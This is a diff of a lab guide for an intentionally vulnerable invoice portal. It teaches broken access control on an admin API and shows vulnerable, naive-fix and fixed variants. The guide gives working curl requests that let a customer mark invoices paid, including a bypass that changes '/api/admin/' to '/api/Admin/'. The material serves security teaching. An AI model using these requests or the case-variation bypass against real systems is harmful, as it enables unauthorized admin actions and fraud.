@@ -13,6 +13,23 @@ severity_reason: A customer runs the back office's admin action: marking invoice
 guide-1-field: customer
 guide-2-field: secret
 guide-2-submit: default
+guide-10-field: customer
+guide-11-field: secret
+guide-11-submit: default
+guide-1-why: Anna is an ordinary customer. She signs in with her own account to see what a customer sees.
+guide-2-why: My invoices: two of hers are open, `NV-2021-0192` (636 SEK) and `NV-2021-0205` (452 SEK). No back office, no Mark paid button.
+guide-3-why: The portal's one client bundle, served to every visitor. It names the back office's Mark paid API: `api/admin/invoices/${n}/paid`.
+guide-4-why: The attacker box signs in as Anna and keeps her session cookie in `~/vulnerable.jar`, so curl calls the API as her.
+guide-5-why: Mark paid for Anna's own invoice, sent as portal.js sends it: the portal's Origin and a JSON body. The API checks only that someone is signed in.
+guide-6-why: My invoices again: `NV-2021-0192` is paid. Nobody paid it.
+guide-7-why: Naive's sessions are their own: the attacker box signs in as Anna again, with the naive part's jar.
+guide-8-why: The naive fix guards every path that starts with `/api/admin/`: the same request, for Anna's other open invoice, is refused with "Admins only."
+guide-9-why: One letter in upper case. `/api/Admin/` doesn't start with `/api/admin/`, so the guard lets it by, but Express matches routes without regard to case: it reaches the admin route.
+guide-10-why: The Victim pane is on Naive's sign-in page. Anna signs in to look at her invoices.
+guide-11-why: My invoices: `NV-2021-0205` is paid too, through the bypass.
+guide-12-why: Fixed's own sign-in for the attacker box, as Anna.
+guide-13-why: The plain request on Fixed: "Admins only." The role check is on the route itself.
+guide-14-why: The upper-case bypass: "Admins only." too. Every spelling that reaches the route meets the route's own check.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html
 source: portal/src/variants/vertical-admin-api
 ---
@@ -46,35 +63,28 @@ and the password:
 midsommar-pole-7
 ```
 
-Her invoice `NV-2021-0192` is **open**: 636 SEK for four coffee mugs. From the attacker box, sign in
-as Anna and keep the session cookie,
+Two of her invoices are **open**: `NV-2021-0192` (636 SEK, four coffee mugs) and `NV-2021-0205`. A
+customer sees no back office and no Mark paid button. But every visitor gets the portal's client
+bundle:
 
-```attacker-terminal
-curl -s -c ~/portal.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/vertical-admin-api/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
+```victim-link
+portal.js
 ```
 
-then read the portal's client bundle and look for API paths:
+`` markPaid: (n) => `api/admin/invoices/${n}/paid` ``: the back office's Mark paid, with the invoice
+number in the path. From the attacker box, sign in as Anna and keep her session cookie,
 
 ```attacker-terminal
-curl -s -b ~/portal.jar http://portal:3000/v/vertical-admin-api/vulnerable/portal.js | grep -o 'api/admin/[^`]*'
+/opt/tools/portal-login.py vertical-admin-api/vulnerable anna.berg midsommar-pole-7
 ```
 
-`api/admin/invoices/${n}/paid`: the back office's Mark paid, with the invoice number in the path.
-The API takes only what the portal's own script sends, the portal's `Origin` and a JSON body, so that
-no other site's form can use a signed-in admin's session. That stops cross-site requests, not Anna:
-curl sends both headers (`--json '{}'` is a JSON POST). Call it for Anna's own invoice:
+and call it for her own invoice, as portal.js would (the portal's `Origin` and a JSON body):
 
 ```attacker-terminal
-curl -s -b ~/portal.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/vulnerable/api/admin/invoices/NV-2021-0192/paid
+curl -s -b ~/vulnerable.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/vulnerable/api/admin/invoices/NV-2021-0192/paid
 ```
 
-`{"number":"NV-2021-0192","status":"paid"}`. Look at her invoices:
-
-```attacker-terminal
-curl -s -b ~/portal.jar http://portal:3000/v/vertical-admin-api/vulnerable/invoices | grep -oP 'NV-2021-0192.*?badge-[a-z]+'
-```
-
-`badge-paid`. Reload **My invoices** in the Victim pane:
+`{"number":"NV-2021-0192","status":"paid"}`. Reload **My invoices** in the Victim pane:
 
 ```victim-link
 invoices
@@ -83,51 +93,56 @@ invoices
 `NV-2021-0192` is **paid**. Nobody paid it. The trace strip shows the API's only check, "signed in
 as anna.berg (customer) → allowed", and the `UPDATE`.
 
-**2. Naive fix.** Reset the customer portal first (the vulnerable demo already paid the invoice),
-then switch to *Naive fix* (press `2`). Someone has added a guard in front of every route: a request
-whose path starts with `/api/admin/` must come from an admin. Sign in as Anna again,
+**2. Naive fix.** Switch to *Naive fix* (press `2`). Someone has added a guard in front of every
+route: a request whose path starts with `/api/admin/` must come from an admin. Sign in as Anna again
+and send the same request, for her other open invoice:
 
 ```attacker-terminal
-curl -s -c ~/portal-naive.jar -o /dev/null -X POST http://portal:3000/v/vertical-admin-api/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
+/opt/tools/portal-login.py vertical-admin-api/naive anna.berg midsommar-pole-7
 ```
 
-and send the same request:
-
 ```attacker-terminal
-curl -s -b ~/portal-naive.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/naive/api/admin/invoices/NV-2021-0192/paid
+curl -s -b ~/naive.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/naive/api/admin/invoices/NV-2021-0205/paid
 ```
 
 `{"error":"Admins only."}`, and the trace shows "role check: … anna.berg is a customer → refused".
 Now write one letter in upper case:
 
 ```attacker-terminal
-curl -s -b ~/portal-naive.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/naive/api/Admin/invoices/NV-2021-0192/paid
+curl -s -b ~/naive.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/naive/api/Admin/invoices/NV-2021-0205/paid
 ```
 
-`{"number":"NV-2021-0192","status":"paid"}`. `/api/Admin/` doesn't start with `/api/admin/`, so the
+`{"number":"NV-2021-0205","status":"paid"}`. `/api/Admin/` doesn't start with `/api/admin/`, so the
 guard lets it through, but Express matches routes without regard to case, so it still reaches the
 admin route. The trace shows only the signed-in check for `POST /api/Admin/…`. Sign in as Anna in
-the Victim pane and her invoice is paid again.
+the Victim pane:
 
-**3. Fixed.** Reset the customer portal first (the bypass paid the invoice), then switch to *Fixed*
-(press `3`). Sign in as Anna with a fresh jar,
-
-```attacker-terminal
-curl -s -c ~/portal-fixed.jar -o /dev/null -X POST http://portal:3000/v/vertical-admin-api/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
+```victim
+anna.berg
 ```
 
-and send both requests:
+```victim
+midsommar-pole-7
+```
+
+`NV-2021-0205` is **paid** too.
+
+**3. Fixed.** Switch to *Fixed* (press `3`), sign in as Anna and send both requests:
 
 ```attacker-terminal
-curl -s -b ~/portal-fixed.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/fixed/api/admin/invoices/NV-2021-0192/paid
+/opt/tools/portal-login.py vertical-admin-api/fixed anna.berg midsommar-pole-7
 ```
 
 ```attacker-terminal
-curl -s -b ~/portal-fixed.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/fixed/api/Admin/invoices/NV-2021-0192/paid
+curl -s -b ~/fixed.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/fixed/api/admin/invoices/NV-2021-0205/paid
+```
+
+```attacker-terminal
+curl -s -b ~/fixed.jar -w '\n' -H 'Origin: http://127.0.0.1:8082' --json '{}' http://portal:3000/v/vertical-admin-api/fixed/api/Admin/invoices/NV-2021-0205/paid
 ```
 
 Both answer `{"error":"Admins only."}`, and so would `API/ADMIN`: the role check is on the route
-itself, so every path that reaches the route meets it. Anna's invoice stays **open**. As admin
+itself, so every path that reaches the route meets it, before any invoice is looked up. As admin
 (`admin`, `nordvik-admin-demo-only`) the back office's **Open invoices** page still marks invoices
 paid in every mode.
 
@@ -143,7 +158,9 @@ api: [requireSignedIn],
 
 `requireSignedIn` proves that the request has a session. It says nothing about the session's role.
 The role check lived in the page that draws the button, and the button is not the only way to send
-the request: `portal.js`, served to everyone, names the path.
+the request: `portal.js`, served to everyone, names the path. (The API also takes only the portal's
+own `Origin` and a JSON body, which keeps other sites' forms from riding an admin's session. It does
+nothing against Anna: curl sends both.)
 
 The naive fix adds a global guard that checks the role for admin paths:
 
